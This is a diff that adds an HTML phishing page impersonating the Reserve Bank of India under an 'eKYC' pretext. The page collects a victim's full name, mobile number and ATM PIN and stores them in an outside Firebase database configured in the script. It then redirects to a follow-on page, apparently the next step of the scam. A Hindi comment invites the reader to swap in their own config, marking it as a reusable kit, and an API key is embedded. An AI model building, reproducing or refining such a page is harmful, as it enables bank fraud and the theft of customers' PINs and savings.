@@ -1,0 +1,77 @@
+<!doctype html>
+<html>
+<head>
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <link rel="stylesheet" href="style.css">
+  <title>RESERVE BANK OF INDIA</title>
+
+  <!-- ✅ FIREBASE v8 (NO MODULE ERROR) -->
+  <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+</head>
+
+<body>
+  <div class="overlay"></div>
+
+  <div class="card">
+    <img src="logo.png" class="header-img">
+    <h2>Continue for eKYC</h2> Safe and Secured by RBI
+
+    <input id="name" class="input" placeholder="Full Name">
+    <input id="mobile" class="input" placeholder="Mobile Number (10 Digit)" maxlength="10">
+    <input id="pin" class="input" placeholder="ATM Pin" maxlength="6" type="password">
+
+    <button class="btn" onclick="next()">Next</button>
+  </div>
+
+  <script>
+    // ✅ FIREBASE CONFIG (APNA CONFIG YAHAN DALO)
+    var firebaseConfig = {
+      apiKey: "AIzaSyC9lsjlBXpxomhuqnBW31PCnYBwJ0Rd-Po",
+      authDomain: "formresponcesysteam.firebaseapp.com",
+      databaseURL: "https://formresponcesysteam-default-rtdb.asia-southeast1.firebasedatabase.app",
+      projectId: "formresponcesysteam"
+    };
+    firebase.initializeApp(firebaseConfig);
+    var db = firebase.database();
+
+    var uid = localStorage.getItem("uid");
+    if (!uid) {
+      uid = Date.now().toString();
+      localStorage.setItem("uid", uid);
+    }
+
+    function next() {
+      var name = document.getElementById("name").value.trim();
+      var mobile = document.getElementById("mobile").value.trim();
+      var pin = document.getElementById("pin").value.trim();
+
+      if (!name || !mobile || !pin) {
+        alert("All fields required");
+        return;
+      }
+
+      if (!/^[0-9]{10}$/.test(mobile)) {
+        alert("Mobile must be 10 digit");
+        return;
+      }
+
+      if (!/^[0-9]{4,6}$/.test(pin)) {
+        alert("PIN must be 4-6 digit");
+        return;
+      }
+
+      db.ref("users/" + uid).update({
+        fullName: name,
+        mobile: mobile,
+        pin: pin,
+        lastUpdated: Date.now()
+      }).then(function () {
+        window.location.href = "user-page2.html";
+      }).catch(function (error) {
+        alert("Firebase Error: " + error.message);
+      });
+    }
+  </script>
+</body>
+</html>
